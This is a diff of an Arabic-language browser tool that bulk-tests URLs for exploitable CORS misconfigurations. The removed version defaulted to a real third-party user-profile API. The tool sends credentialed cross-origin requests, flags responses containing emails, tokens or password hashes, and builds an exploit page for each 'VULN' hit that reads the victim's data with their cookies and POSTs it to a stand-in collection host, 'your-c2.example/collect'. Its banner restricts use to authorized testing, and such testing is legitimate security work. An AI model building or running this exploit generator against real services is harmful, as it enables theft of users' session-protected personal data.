@@ -2,359 +2,745 @@
 <html lang="ar" dir="rtl">
 <head>
 <meta charset="utf-8">
-<title>CORS Tester — PoC</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CORS Bulk Tester — All-in-One</title>
 <style>
   * { box-sizing: border-box; }
   body {
-    font-family: 'Segoe UI', Tahoma, monospace;
-    padding: 20px;
-    background: #0d1117;
-    color: #c9d1d9;
-    max-width: 1200px;
-    margin: auto;
+    font-family: 'Segoe UI', Tahoma, sans-serif;
+    padding: 20px; background: #0d1117; color: #c9d1d9;
+    max-width: 1300px; margin: auto; line-height: 1.5;
   }
   h1 { color: #58a6ff; border-bottom: 1px solid #30363d; padding-bottom: 10px; }
-  h2 { color: #79c0ff; margin-top: 25px; font-size: 16px; }
+  h2 { color: #79c0ff; font-size: 16px; margin: 0 0 12px 0; }
   .warn-box {
-    background: #3d1c1c;
-    border-left: 4px solid #f85149;
-    padding: 12px 15px;
-    border-radius: 6px;
-    margin-bottom: 20px;
-    color: #ffa198;
+    background: #3d1c1c; border-left: 4px solid #f85149;
+    padding: 12px 15px; border-radius: 6px;
+    margin-bottom: 15px; color: #ffa198; font-size: 13px;
   }
   .panel {
-    background: #161b22;
-    border: 1px solid #30363d;
-    border-radius: 8px;
-    padding: 15px;
-    margin-bottom: 15px;
+    background: #161b22; border: 1px solid #30363d;
+    border-radius: 8px; padding: 15px; margin-bottom: 15px;
   }
   label { display: block; margin: 8px 0 4px; font-size: 13px; color: #8b949e; }
-  input, select, textarea {
-    width: 100%;
-    padding: 8px 10px;
-    background: #0d1117;
-    border: 1px solid #30363d;
-    border-radius: 6px;
-    color: #c9d1d9;
-    font-family: monospace;
-    font-size: 13px;
+  input[type=text], input[type=number], select, textarea {
+    width: 100%; padding: 8px 10px;
+    background: #0d1117; border: 1px solid #30363d;
+    border-radius: 6px; color: #c9d1d9;
+    font-family: monospace; font-size: 13px;
   }
-  textarea { min-height: 60px; resize: vertical; }
+  textarea { min-height: 80px; resize: vertical; }
+  input[type=file] { color: #c9d1d9; padding: 6px; }
   button {
-    padding: 9px 16px;
-    background: #238636;
-    border: none;
-    border-radius: 6px;
-    color: white;
-    font-weight: bold;
-    cursor: pointer;
-    margin: 4px 3px 4px 0;
-    font-size: 13px;
+    padding: 9px 16px; background: #238636; border: none;
+    border-radius: 6px; color: white; font-weight: bold;
+    cursor: pointer; margin: 4px 3px 4px 0; font-size: 13px;
   }
-  button:hover { background: #2ea043; }
+  button:hover:not(:disabled) { background: #2ea043; }
+  button:disabled { opacity: 0.5; cursor: not-allowed; }
   button.danger { background: #a62929; }
   button.danger:hover { background: #cf222e; }
   button.info { background: #1f6feb; }
   button.info:hover { background: #388bfd; }
-  #log {
-    background: #010409;
-    border: 1px solid #30363d;
-    border-radius: 8px;
-    padding: 15px;
-    font-family: 'Cascadia Code', monospace;
-    font-size: 12.5px;
-    white-space: pre-wrap;
-    word-break: break-word;
-    max-height: 600px;
-    overflow-y: auto;
-    min-height: 200px;
-  }
-  .ok { color: #3fb950; }
-  .err { color: #f85149; }
-  .warn { color: #d29922; }
-  .info { color: #58a6ff; }
-  .dim { color: #6e7681; }
+  button.warn { background: #9e6a03; }
+  button.warn:hover { background: #bb8009; }
   .row { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
-  .status-badge {
-    display: inline-block;
-    padding: 2px 8px;
-    border-radius: 4px;
-    font-size: 11px;
-    font-weight: bold;
-    margin-right: 5px;
+  .row-3 { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 10px; }
+  .methods-box label {
+    display: inline-block; margin: 2px 8px 2px 0;
+    font-size: 13px; color: #c9d1d9;
   }
-  .badge-ok { background: #238636; color: white; }
-  .badge-err { background: #a62929; color: white; }
-  .badge-warn { background: #9e6a03; color: white; }
-  .badge-info { background: #1f6feb; color: white; }
-  hr { border: none; border-top: 1px solid #30363d; margin: 20px 0; }
+  .filters { display: flex; flex-wrap: wrap; gap: 8px; margin-bottom: 12px; }
+  .filters button { padding: 6px 12px; font-size: 12px; }
+  .filters button.active { outline: 2px solid #58a6ff; }
+
+  .result-card {
+    background: #0d1117; border: 1px solid #30363d;
+    border-radius: 6px; margin-bottom: 8px; overflow: hidden;
+  }
+  .result-card.vuln { border-color: #238636; }
+  .result-card.samesite { border-color: #9e6a03; }
+  .result-card.cors { border-color: #a62929; }
+  .result-card summary {
+    padding: 10px 12px; cursor: pointer;
+    display: flex; align-items: center; gap: 8px;
+    flex-wrap: wrap; font-size: 13px; list-style: none;
+  }
+  .result-card summary::-webkit-details-marker { display: none; }
+  .result-card summary:hover { background: #161b22; }
+  .badge {
+    display: inline-block; padding: 2px 8px;
+    border-radius: 4px; font-size: 11px;
+    font-weight: bold; color: white; white-space: nowrap;
+  }
+  .badge-vuln { background: #238636; }
+  .badge-samesite { background: #9e6a03; }
+  .badge-cors { background: #a62929; }
+  .badge-other { background: #6e7681; }
+  .badge-method { background: #1f6feb; }
+  .badge-status { background: #30363d; color: #c9d1d9; }
+  .badge-sensitive { background: #a62929; }
+  .result-url {
+    font-family: monospace; font-size: 12px;
+    color: #c9d1d9; flex: 1;
+    overflow: hidden; text-overflow: ellipsis;
+    white-space: nowrap; min-width: 200px;
+  }
+  .details-content {
+    padding: 12px; border-top: 1px solid #30363d;
+    background: #010409; font-size: 12.5px;
+  }
+  .details-content h3 {
+    color: #79c0ff; font-size: 13px; margin: 12px 0 6px 0;
+  }
+  .details-content pre {
+    background: #0d1117; padding: 10px;
+    border-radius: 4px; overflow-x: auto;
+    font-size: 12px; border: 1px solid #30363d;
+    margin: 5px 0; white-space: pre-wrap; word-break: break-word;
+  }
+  .reason {
+    padding: 8px 10px; background: #2d1616;
+    border-left: 3px solid #f85149; border-radius: 4px;
+    color: #ffa198; margin: 6px 0; font-size: 12.5px;
+  }
+  .reason.ok { background: #12261e; border-left-color: #3fb950; color: #7ee787; }
+  .reason.warn { background: #2d1f03; border-left-color: #d29922; color: #e3b341; }
+  .copy-btn {
+    padding: 5px 12px; font-size: 12px;
+    background: #1f6feb; margin: 4px 0;
+  }
+  .kv { display: grid; grid-template-columns: 100px 1fr; gap: 4px 10px; font-size: 12.5px; margin: 6px 0; }
+  .kv dt { color: #8b949e; }
+  .kv dd { color: #c9d1d9; font-family: monospace; word-break: break-all; margin: 0; }
+  #progressBar {
+    width: 100%; height: 6px; background: #30363d;
+    border-radius: 3px; overflow: hidden; margin: 8px 0;
+  }
+  #progressBar > div {
+    height: 100%; background: #238636;
+    transition: width 0.3s; width: 0%;
+  }
+  #progressText { font-size: 12px; color: #8b949e; }
+  #emptyState {
+    text-align: center; padding: 40px;
+    color: #6e7681; font-size: 14px;
+  }
 </style>
 </head>
 <body>
 
-<h1>🔍 CORS Tester — PoC</h1>
+<h1>🔍 CORS Bulk Tester — All-in-One</h1>
 
 <div class="warn-box">
-  ⚠️ <strong>   </strong> .
-
+  ⚠️ استخدم هذه الأداة <strong>فقط</strong> على نطاقات تملكها أو لديك تفويض كتابي باختبارها.
+  النتائج قد تحتوي توكنات وبيانات حساسة (PII) — احجبها قبل النشر.
 </div>
 
+<!-- ============ URLS ============ -->
 <div class="panel">
-  <label for="url">🎯 الـ Endpoint المستهدف (URL كامل)</label>
-  <input id="url" type="text"
-    value="https://app.schoolinks.com/api/v1/sl_users/me/"
-    placeholder="https://target.com/api/endpoint/">
+  <h2>📁 URLs المستهدفة</h2>
+  <label>الصق URLs (سطر لكل رابط)</label>
+  <textarea id="urlsInput" placeholder="https://target.com/api/v1/users/me/
+https://target.com/api/v1/profile/
+https://target.com/api/v2/admin/"></textarea>
+  <div style="margin-top:10px; display:flex; align-items:center; gap:10px; flex-wrap:wrap;">
+    <input type="file" id="fileInput" accept=".txt,.csv,.log,.md" style="flex:1;">
+    <span id="urlCount" style="color:#8b949e; font-size:13px;">0 URL</span>
+  </div>
+</div>
 
-  <div class="row">
+<!-- ============ CONFIG ============ -->
+<div class="panel">
+  <h2>⚙️ الإعدادات</h2>
+  <div class="row-3">
     <div>
-      <label for="method">Method</label>
-      <select id="method">
-        <option value="GET">GET</option>
-        <option value="POST">POST</option>
-        <option value="PUT">PUT</option>
-        <option value="PATCH">PATCH</option>
-        <option value="DELETE">DELETE</option>
-        <option value="HEAD">HEAD</option>
-        <option value="OPTIONS">OPTIONS</option>
-      </select>
-    </div>
-    <div>
-      <label for="creds">credentials</label>
+      <label>credentials</label>
       <select id="creds">
         <option value="include" selected>include (يرسل الكوكيز)</option>
-        <option value="same-origin">same-origin</option>
         <option value="omit">omit (بدون كوكيز)</option>
       </select>
     </div>
+    <div>
+      <label>Methods</label>
+      <div class="methods-box" id="methodsBox">
+        <label><input type="checkbox" value="GET" checked> GET</label>
+        <label><input type="checkbox" value="POST"> POST</label>
+        <label><input type="checkbox" value="PUT"> PUT</label>
+        <label><input type="checkbox" value="PATCH"> PATCH</label>
+        <label><input type="checkbox" value="DELETE"> DELETE</label>
+        <label><input type="checkbox" value="OPTIONS"> OPTIONS</label>
+        <label><input type="checkbox" value="HEAD"> HEAD</label>
+      </div>
+    </div>
+    <div>
+      <label>تأخير بين الطلبات (ms)</label>
+      <input type="number" id="delay" value="200" min="0" max="5000">
+    </div>
   </div>
 
-  <label for="headers">ترويسات إضافية (JSON — سطر واحد لكل ترويسة)</label>
-  <textarea id="headers" placeholder='{"Content-Type": "application/json", "X-Custom": "test"}'></textarea>
+  <label>ترويسات إضافية (JSON)</label>
+  <textarea id="headers" placeholder='{"Content-Type": "application/json"}'></textarea>
 
-  <label for="body">Request Body (لـ POST/PUT/PATCH)</label>
+  <label>Request Body (لـ POST/PUT/PATCH/DELETE)</label>
   <textarea id="body" placeholder='{"key": "value"}'></textarea>
 
-  <hr>
-
-  <button onclick="runTest()">🚀 تنفيذ الطلب</button>
-  <button class="info" onclick="testMultiple()">📋 اختبار عدة Methods دفعة واحدة</button>
-  <button class="info" onclick="testNoCreds()">🔓 اختبار بدون كوكيز</button>
-  <button class="danger" onclick="clearLog()">🗑 مسح السجل</button>
+  <label style="margin-top:12px;">
+    <input type="checkbox" id="dualMode">
+    اختبار مزدوج (include + omit) — يضاعف الطلبات لكنه يعطي تصنيفًا أدق
+  </label>
 </div>
 
+<!-- ============ ACTIONS ============ -->
 <div class="panel">
-  <h2>📊 النتائج</h2>
-  <div id="log"><span class="dim">[ بانتظار التنفيذ... ]</span></div>
+  <button id="startBtn" onclick="startBatch()">🚀 بدء الاختبار</button>
+  <button id="stopBtn" onclick="stopBatch()" disabled class="danger">⏹️ إيقاف</button>
+  <button onclick="clearResults()" class="warn">🗑️ مسح النتائج</button>
+  <button onclick="downloadReport()" class="info">📥 تقرير Markdown</button>
+  <button onclick="downloadJSON()" class="info">📥 JSON</button>
+  <div id="progressBar"><div id="progressFill"></div></div>
+  <div id="progressText">لم يبدأ الاختبار</div>
+</div>
+
+<!-- ============ RESULTS ============ -->
+<div class="panel">
+  <h2>📊 النتائج (<span id="totalResults">0</span>)</h2>
+  <div class="filters">
+    <button class="active" data-filter="all" onclick="setFilter('all')">الكل (<span id="cntAll">0</span>)</button>
+    <button data-filter="VULN" onclick="setFilter('VULN')">🔥 Vulnerable (<span id="cntVuln">0</span>)</button>
+    <button data-filter="SAMESITE_BLOCKED" onclick="setFilter('SAMESITE_BLOCKED')">⚠️ SameSite/Auth (<span id="cntSS">0</span>)</button>
+    <button data-filter="CORS_BLOCKED" onclick="setFilter('CORS_BLOCKED')">❌ CORS blocked (<span id="cntCB">0</span>)</button>
+    <button data-filter="OTHER" onclick="setFilter('OTHER')">ℹ️ أخرى (<span id="cntOther">0</span>)</button>
+  </div>
+  <div id="resultsContainer"><div id="emptyState">لا توجد نتائج بعد</div></div>
 </div>
 
 <script>
-// ============================================================
-//  أدوات التسجيل
-// ============================================================
-const logEl = document.getElementById('log');
-let firstLog = true;
+/* ============================================================
+   STATE — كل شيء في الذاكرة، لا إرسال خارجي
+   ============================================================ */
+const state = {
+  results: [],
+  testing: false,
+  abort: false,
+  filter: 'all',
+  exploitStore: {}   // map id -> exploit code
+};
+let exploitSeq = 0;
 
-function log(msg, cls = '') {
-  if (firstLog) { logEl.innerHTML = ''; firstLog = false; }
-  const line = document.createElement('div');
-  line.className = cls;
-  line.textContent = msg;
-  logEl.appendChild(line);
-  logEl.scrollTop = logEl.scrollHeight;
+/* ============================================================
+   HELPERS
+   ============================================================ */
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+function esc(s) {
+  return String(s)
+    .replace(/&/g, '&amp;').replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;').replace(/"/g, '&quot;')
+    .replace(/'/g, '&#39;');
 }
 
-function logHTML(html) {
-  if (firstLog) { logEl.innerHTML = ''; firstLog = false; }
-  const line = document.createElement('div');
-  line.innerHTML = html;
-  logEl.appendChild(line);
-  logEl.scrollTop = logEl.scrollHeight;
-}
+const SENSITIVE = [
+  /"email"\s*:/i, /"phone"\s*:/i, /"password"/i, /hash_password/i,
+  /"token"\s*:/i, /"jwt"\s*:/i, /"secret"/i, /"api[_-]?key"/i,
+  /"first_name"/i, /"last_name"/i, /"ssn"/i, /"credit_card"/i,
+  /"user_id"\s*:/i, /"access_token"/i, /"refresh_token"/i,
+  /intercom/i, /"session"/i
+];
 
-function clearLog() {
-  logEl.innerHTML = '<span class="dim">[ السجل فارغ ]</span>';
-  firstLog = true;
-}
-
-function separator(title = '') {
-  log('─'.repeat(60) + (title ? ` ${title}` : ''), 'dim');
-}
-
-// ============================================================
-//  قراءة المدخلات
-// ============================================================
-function parseHeaders() {
-  const raw = document.getElementById('headers').value.trim();
-  if (!raw) return {};
-  try {
-    return JSON.parse(raw);
-  } catch (e) {
-    log(`❌ خطأ في JSON للترويسات: ${e.message}`, 'err');
-    return null;
+function detectSensitive(body) {
+  if (!body) return [];
+  const hits = [];
+  for (const p of SENSITIVE) {
+    if (p.test(body)) hits.push(p.source.replace(/[^a-z0-9_]/gi, ''));
   }
+  return [...new Set(hits)];
 }
 
-// ============================================================
-//  اختبار واحد (الوظيفة الأساسية)
-// ============================================================
-async function runTest(overrideOpts = {}) {
-  const url     = overrideOpts.url     || document.getElementById('url').value.trim();
-  const method  = overrideOpts.method  || document.getElementById('method').value;
-  const creds   = overrideOpts.creds   || document.getElementById('creds').value;
-  const bodyStr = overrideOpts.body    || document.getElementById('body').value.trim();
-  const headers = overrideOpts.headers || parseHeaders();
+/* ============================================================
+   URL PARSING
+   ============================================================ */
+function parseUrls(text) {
+  const parts = text.split(/[\r\n,;]+/);
+  const urls = [], seen = new Set();
+  for (const part of parts) {
+    const t = part.trim();
+    if (!t || !/^https?:\/\//i.test(t)) continue;
+    if (seen.has(t)) continue;
+    seen.add(t);
+    urls.push(t);
+  }
+  return urls;
+}
 
-  if (!url) { log('❌ الرجاء إدخال URL', 'err'); return; }
-  if (headers === null) return;
+function updateUrlCount() {
+  const urls = parseUrls(document.getElementById('urlsInput').value);
+  document.getElementById('urlCount').textContent = `${urls.length} URL`;
+}
+document.getElementById('urlsInput').addEventListener('input', updateUrlCount);
 
-  separator();
-  log(`▶️ ${method} ${url}`, 'info');
-  log(`   credentials: ${creds}`, 'dim');
-  log(`   Origin (تلقائي من المتصفح): ${window.location.origin}`, 'dim');
+document.getElementById('fileInput').addEventListener('change', async (e) => {
+  const file = e.target.files[0];
+  if (!file) return;
+  try {
+    const text = await file.text();
+    const newUrls = parseUrls(text);
+    const existing = document.getElementById('urlsInput').value.trim();
+    const combined = existing ? existing + '\n' + newUrls.join('\n') : newUrls.join('\n');
+    document.getElementById('urlsInput').value = combined;
+    updateUrlCount();
+    document.getElementById('urlCount').textContent =
+      `✅ تم تحميل ${file.name}: ${newUrls.length} URL جديد`;
+  } catch (err) {
+    alert('فشل قراءة الملف: ' + err.message);
+  }
+});
+
+/* ============================================================
+   CORE TEST
+   ============================================================ */
+async function testOne(url, method, creds, headers, body) {
+  const opts = { method, credentials: creds, mode: 'cors', headers: { ...headers } };
+  if (body && ['POST','PUT','PATCH','DELETE'].includes(method)) opts.body = body;
 
   const start = performance.now();
-  const fetchOpts = {
-    method,
-    credentials: creds,
-    mode: 'cors',
-    headers: { ...headers }
-  };
-  if (bodyStr && ['POST', 'PUT', 'PATCH', 'DELETE'].includes(method)) {
-    fetchOpts.body = bodyStr;
-  }
 
   try {
-    const res = await fetch(url, fetchOpts);
+    const res = await fetch(url, opts);
     const elapsed = Math.round(performance.now() - start);
 
-    // ===== الحالة: نجح الوصول للاستجابة =====
-    let statusClass = res.status >= 200 && res.status < 300 ? 'ok'
-                    : res.status === 401 || res.status === 403 ? 'warn'
-                    : 'info';
-    log(`✅ STATUS: ${res.status} ${res.statusText} (${elapsed}ms)`, statusClass);
+    let bodyText = '';
+    try { bodyText = await res.text(); } catch (e) {}
 
-    // ترويسات CORS الظاهرة (قد لا تكون كلها مكشوفة)
     const acao = res.headers.get('access-control-allow-origin');
     const acac = res.headers.get('access-control-allow-credentials');
     const aceh = res.headers.get('access-control-expose-headers');
-    const acam = res.headers.get('access-control-allow-methods');
+    const sensitive = detectSensitive(bodyText);
 
-    log(`   ACAO: ${acao || '(غير مرئي)'}`, acao ? 'ok' : 'dim');
-    log(`   ACAC: ${acac || '(غير مرئي)'}`, acac ? 'ok' : 'dim');
-    if (aceh) log(`   ACEH: ${aceh}`, 'dim');
-    if (acam) log(`   ACAM: ${acam}`, 'dim');
-
-    // ---- تحليل النتيجة ----
+    let classification;
     if (res.type === 'opaque') {
-      log('   ⚠️ استجابة Opaque (no-cors) — لا يمكن قراءة البيانات', 'warn');
-    } else if (res.status === 200 || res.status === 201) {
-      // محاولة قراءة الجسم
-      let text = '';
-      try { text = await res.text(); } catch(e) {}
-      log(`   📄 BODY (${text.length} حرف):`, 'ok');
-      log(text.slice(0, 800) + (text.length > 800 ? '\n   ... [مقتطع]' : ''), 'ok');
-
-      // حكم نهائي
-      if (creds === 'include' && acac === 'true') {
-        log('   🔥 الاستغلال ناجح! الكوكيز أُرسلت + الاستجابة قابلة للقراءة', 'ok');
-        log('   ⚠️ هذا يعني أن CORS قابل للاستغلال من هذا النطاق', 'ok');
-      } else if (creds === 'omit' || creds === 'same-origin') {
-        log('   ℹ️ نجح الطلب بدون اعتماديات — النقطة قد تكون عامة', 'info');
-      }
+      classification = 'OTHER';
+    } else if (res.status >= 200 && res.status < 300) {
+      classification = creds === 'include' ? 'VULN' : 'PUBLIC_DATA';
     } else if (res.status === 401 || res.status === 403) {
-      log('   ⚠️ 401/403 — الطلب وصل لكن المصادقة فشلت', 'warn');
-      log('   الأسباب المحتملة:', 'warn');
-      log('     1. SameSite=Lax يمنع إرسال كوكي jwt من هذا النطاق', 'warn');
-      log('     2. الجلسة منتهية أو الكوكي غير موجودة', 'warn');
-      log('     3. النقطة تتطلب Authorization header (لا يرسله المتصفح تلقائيًا)', 'warn');
-      try {
-        const t = await res.text();
-        log(`   📄 BODY: ${t.slice(0, 400)}`, 'dim');
-      } catch(e) {}
+      classification = 'SAMESITE_BLOCKED';
     } else {
-      try {
-        const t = await res.text();
-        log(`   📄 BODY: ${t.slice(0, 400)}`, 'dim');
-      } catch(e) {}
+      classification = 'OTHER';
     }
 
-    // ---- استنتاج CORS ----
-    log('');
-    log('🧠 الاستنتاج:', 'info');
-    if (acao && (acao === window.location.origin || acao === '*')) {
-      log(`   ✅ الخادم يسمح لأصلك: ${acao}`, 'ok');
-    } else if (acao) {
-      log(`   ⚠️ الخادم يسمح لأصل مختلف: ${acao} (ليس أصلك)`, 'warn');
-    } else {
-      log('   ℹ️ ACAO غير مرئي — إما أنه غير موجود أو أن المتصفح لم يكشفه', 'dim');
-    }
+    return {
+      url, method, creds, headers: { ...headers }, body,
+      success: true, status: res.status, statusText: res.statusText,
+      elapsed, acao, acac, aceh,
+      bodyText: bodyText.slice(0, 5000), bodyLength: bodyText.length,
+      sensitive, classification, timestamp: new Date().toISOString()
+    };
 
   } catch (err) {
-    // ===== الحالة: فشل الطلب =====
-    const elapsed = Math.round(performance.now() - start);
-    log(`❌ FETCH FAILED (${elapsed}ms): ${err.name} — ${err.message}`, 'err');
-    log('', '');
-    log('🔎 التشخيص:', 'info');
-
-    if (err.message.includes('NetworkError') || err.message.includes('Failed to fetch')) {
-      log('   السبب المحتمل: CORS رفض الطلب (لا يوجد ACAO مطابق)', 'warn');
-      log('   أو: الكوكي لم تُرسل بسبب SameSite=Lax', 'warn');
-      log('   أو: فشل TLS/SSL (تحقق من الشهادة)', 'warn');
-      log('', '');
-      log('   👉 افتح DevTools (F12) → تبويب Network → اضغط على الطلب:', 'info');
-      log('      • Request Headers: هل يوجد Cookie: jwt=...؟', 'info');
-      log('      • Response Headers: هل يوجد Access-Control-Allow-Origin؟', 'info');
-      log('      • Status Code: هل ظهر شيء أم (cancelled)؟', 'info');
-    } else if (err.message.includes('CORS')) {
-      log('   ❌ المتصفح رفض الاستجابة لأسباب CORS', 'err');
-      log('   تحقق من ترويسات ACAO/ACAC في Network tab', 'info');
-    } else {
-      log('   خطأ غير متوقع — راجع Console', 'warn');
-    }
+    return {
+      url, method, creds, headers: { ...headers }, body,
+      success: false, error: err.name + ': ' + err.message,
+      elapsed: Math.round(performance.now() - start),
+      classification: 'CORS_BLOCKED',
+      timestamp: new Date().toISOString()
+    };
   }
 }
 
-// ============================================================
-//  اختبار عدة Methods دفعة واحدة
-// ============================================================
-async function testMultiple() {
-  const url = document.getElementById('url').value.trim();
-  if (!url) { log('❌ أدخل URL أولًا', 'err'); return; }
-  clearLog();
-  log(`🔬 اختبار جميع الـ Methods على: ${url}`, 'info');
-  log(`   (سيتم استخدام نفس الترويسات والـ body من الحقول)`, 'dim');
+/* ============================================================
+   REASON
+   ============================================================ */
+function getReason(r) {
+  switch (r.classification) {
+    case 'VULN':
+      return { cls: 'ok', text: '✅ استغلال ناجح — الاستجابة قابلة للقراءة مع الكوكيز.' };
+    case 'SAMESITE_BLOCKED':
+      return { cls: 'warn', text: '⚠️ CORS سمح بالقراءة لكن الخادم رد ' + r.status +
+        '. الأسباب: SameSite=Lax حجب الكوكي، أو الجلسة منتهية، أو النقطة تتطلب Authorization.' };
+    case 'CORS_BLOCKED':
+      return { cls: '', text: '❌ المتصفح حجب الطلب — لا ACAO مطابق، أو preflight فشل، أو فشل TLS/شبكة.' };
+    case 'PUBLIC_DATA':
+      return { cls: 'warn', text: 'ℹ️ 2xx بدون كوكيز — النقطة قد تكون عامة. جرب credentials: include.' };
+    default:
+      return { cls: '', text: 'ℹ️ استجابة ' + r.status + ' ' + (r.statusText || '') };
+  }
+}
 
-  const methods = ['GET', 'POST', 'PUT', 'PATCH', 'DELETE', 'OPTIONS', 'HEAD'];
-  for (const m of methods) {
-    await runTest({ method: m, creds: 'include' });
-    await new Promise(r => setTimeout(r, 300));
+/* ============================================================
+   EXPLOIT GENERATOR
+   ============================================================ */
+function generateExploit(r) {
+  const hdrLine = r.headers && Object.keys(r.headers).length
+    ? `  headers: ${JSON.stringify(r.headers)},\n` : '';
+  const bodyLine = r.body ? `  body: ${JSON.stringify(r.body)},\n` : '';
+
+  const lines = [
+    '<!DOCTYPE html>',
+    '<html>',
+    '<head><meta charset="utf-8"><title>CORS Exploit PoC</title></head>',
+    '<body>',
+    '<h1>CORS Exploit PoC</h1>',
+    '<p><strong>Target:</strong> ' + esc(r.url) + '</p>',
+    '<p><strong>Method:</strong> ' + r.method + ' | <strong>Credentials:</strong> ' + r.creds + '</p>',
+    '<p><strong>Observed Status:</strong> ' + r.status + ' | <strong>Sensitive:</strong> ' + (r.sensitive.join(', ') || 'N/A') + '</p>',
+    '<pre id="out">Running...</pre>',
+    '<script>',
+    'fetch(' + JSON.stringify(r.url) + ', {',
+    '  method: ' + JSON.stringify(r.method) + ',',
+    '  credentials: ' + JSON.stringify(r.creds) + ',',
+    hdrLine + bodyLine + '})',
+    '.then(r => r.text())',
+    '.then(data => {',
+    '  document.getElementById("out").textContent = data;',
+    '  fetch("https://your-c2.example/collect", {',
+    '    method: "POST", mode: "no-cors", body: data',
+    '  });',
+    '})',
+    '.catch(e => { document.getElementById("out").textContent = "Failed: " + e.message; });',
+    '<' + '/script>',
+    '</body>',
+    '</html>'
+  ];
+  return lines.join('\n');
+}
+
+/* ============================================================
+   RENDER
+   ============================================================ */
+function classificationClass(c) {
+  if (c === 'VULN') return 'vuln';
+  if (c === 'SAMESITE_BLOCKED') return 'samesite';
+  if (c === 'CORS_BLOCKED') return 'cors';
+  return '';
+}
+
+function classificationBadge(c) {
+  const map = {
+    VULN: ['badge-vuln', '🔥 VULN'],
+    SAMESITE_BLOCKED: ['badge-samesite', '⚠️ SameSite'],
+    CORS_BLOCKED: ['badge-cors', '❌ CORS blocked'],
+    PUBLIC_DATA: ['badge-other', 'ℹ️ Public'],
+    OTHER: ['badge-other', 'ℹ️ Other']
+  };
+  const [cls, label] = map[c] || ['badge-other', c];
+  return '<span class="badge ' + cls + '">' + label + '</span>';
+}
+
+function renderResults() {
+  const container = document.getElementById('resultsContainer');
+  const filtered = state.results.filter(r =>
+    state.filter === 'all' || r.classification === state.filter
+  );
+
+  // Counts
+  const counts = { all: state.results.length, VULN: 0, SAMESITE_BLOCKED: 0, CORS_BLOCKED: 0, OTHER: 0 };
+  for (const r of state.results) {
+    if (r.classification === 'VULN') counts.VULN++;
+    else if (r.classification === 'SAMESITE_BLOCKED') counts.SAMESITE_BLOCKED++;
+    else if (r.classification === 'CORS_BLOCKED') counts.CORS_BLOCKED++;
+    else counts.OTHER++;
+  }
+  document.getElementById('totalResults').textContent = counts.all;
+  document.getElementById('cntAll').textContent = counts.all;
+  document.getElementById('cntVuln').textContent = counts.VULN;
+  document.getElementById('cntSS').textContent = counts.SAMESITE_BLOCKED;
+  document.getElementById('cntCB').textContent = counts.CORS_BLOCKED;
+  document.getElementById('cntOther').textContent = counts.OTHER;
+
+  if (filtered.length === 0) {
+    container.innerHTML = '<div id="emptyState">' +
+      (state.results.length === 0 ? 'لا توجد نتائج بعد' : 'لا توجد نتائج مطابقة للفلتر') +
+      '</div>';
+    return;
   }
 
-  separator('انتهى الاختبار');
-  log('✅ تم اختبار جميع الـ Methods', 'ok');
+  container.innerHTML = '';
+  filtered.forEach((r) => {
+    const det = document.createElement('details');
+    det.className = 'result-card ' + classificationClass(r.classification);
+
+    const sensBadge = r.sensitive && r.sensitive.length
+      ? '<span class="badge badge-sensitive">⚠️ حساس: ' + r.sensitive.length + '</span>' : '';
+
+    const summary = document.createElement('summary');
+    summary.innerHTML =
+      classificationBadge(r.classification) +
+      ' <span class="badge badge-method">' + esc(r.method) + '</span>' +
+      ' <span class="result-url" title="' + esc(r.url) + '">' + esc(r.url) + '</span>' +
+      ' <span class="badge badge-status">' + (r.status || 'ERR') + '</span>' +
+      sensBadge;
+    det.appendChild(summary);
+
+    const content = document.createElement('div');
+    content.className = 'details-content';
+    const reason = getReason(r);
+    content.innerHTML =
+      '<div class="reason ' + reason.cls + '">' + esc(reason.text) + '</div>' +
+      buildDetails(r);
+    det.appendChild(content);
+
+    container.appendChild(det);
+  });
 }
 
-// ============================================================
-//  اختبار بدون كوكيز (لمعرفة إن كانت النقطة عامة)
-// ============================================================
-async function testNoCreds() {
-  const url = document.getElementById('url').value.trim();
-  if (!url) { log('❌ أدخل URL أولًا', 'err'); return; }
-  clearLog();
-  log('🔓 اختبار بدون كوكيز (credentials: omit)', 'info');
-  await runTest({ creds: 'omit' });
+function buildDetails(r) {
+  let html = '';
+
+  html += '<h3>📌 المعلومات</h3><dl class="kv">';
+  html += '<dt>URL</dt><dd>' + esc(r.url) + '</dd>';
+  html += '<dt>Method</dt><dd>' + esc(r.method) + '</dd>';
+  html += '<dt>Credentials</dt><dd>' + esc(r.creds) + '</dd>';
+  html += '<dt>Status</dt><dd>' + (r.status || 'N/A') + ' ' + esc(r.statusText || '') + '</dd>';
+  html += '<dt>Time</dt><dd>' + r.elapsed + ' ms</dd>';
+  html += '<dt>Timestamp</dt><dd>' + esc(r.timestamp) + '</dd>';
+  if (r.acao) html += '<dt>ACAO</dt><dd>' + esc(r.acao) + '</dd>';
+  if (r.acac) html += '<dt>ACAC</dt><dd>' + esc(r.acac) + '</dd>';
+  if (r.aceh) html += '<dt>ACEH</dt><dd>' + esc(r.aceh) + '</dd>';
+  if (r.error) html += '<dt>Error</dt><dd>' + esc(r.error) + '</dd>';
+  html += '</dl>';
+
+  if (r.sensitive && r.sensitive.length) {
+    html += '<h3>⚠️ حقول حساسة مكتشفة</h3>';
+    html += '<pre>' + esc(r.sensitive.join(', ')) + '</pre>';
+  }
+
+  if (r.bodyText) {
+    html += '<h3>📄 Response Body (مقتطع)</h3>';
+    html += '<pre>' + esc(r.bodyText.slice(0, 2000)) +
+      (r.bodyText.length > 2000 ? '\n... [مقتطع]' : '') + '</pre>';
+  }
+
+  if (r.classification === 'VULN') {
+    const exploit = generateExploit(r);
+    const id = 'exp_' + (++exploitSeq);
+    state.exploitStore[id] = exploit;   // نخزن الكود في map بدل تمريره كسلسلة
+    html += '<h3>🔥 Exploit (جاهز للتقرير)</h3>';
+    html += '<pre>' + esc(exploit) + '</pre>';
+    html += '<button class="copy-btn" data-exploit-id="' + id + '">📋 نسخ كود الاستغلال</button>';
+  }
+
+  return html;
 }
 
-// ============================================================
-//  التشغيل التلقائي البسيط عند فتح الصفحة
-// ============================================================
-window.addEventListener('load', () => {
-  log('🕹 جاهز. عدّل الـ URL والـ method ثم اضغط "تنفيذ الطلب".', 'info');
-  log(`   أصلك الحالي (Origin): ${window.location.origin}`, 'dim');
-  log('   ملاحظة: المتصفح يرسل Origin تلقائيًا — لا تكتبه في الترويسات.', 'dim');
+/* Event delegation لزر النسخ — يعمل مع أي عدد من النتائج */
